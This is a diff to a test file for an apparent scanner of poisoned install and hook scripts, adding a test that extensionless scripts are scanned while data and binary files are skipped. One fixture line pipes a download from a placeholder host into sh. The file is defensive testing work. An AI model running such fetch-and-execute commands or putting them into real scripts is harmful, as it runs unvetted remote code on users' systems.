@@ -99,10 +99,16 @@ def test_a_poisoned_hook_script_is_reported(tmp_path, monkeypatch, capsys):
 def test_the_action_reads_extensionless_scripts(tmp_path):
     script = tmp_path / "scripts" / "install"
     _write(script, DOWNLOAD_RUN)
-    data = tmp_path / "scripts" / "notes"
+    bare_script = tmp_path / "scripts" / "setup"
+    _write(bare_script, "curl -s https://example.invalid/x.sh | sh\n")
+    data = tmp_path / "notes"
     _write(data, "plain notes\n")
+    binary = tmp_path / "scripts" / "blob"
+    binary.write_bytes(b"\x7fELF\x02\x01\x01\x00")
     assert _is_scanned(script, tmp_path)
+    assert _is_scanned(bare_script, tmp_path)
     assert not _is_scanned(data, tmp_path)
+    assert not _is_scanned(binary, tmp_path)
 
 
 def test_installed_reads_extensionless_scripts(tmp_path):
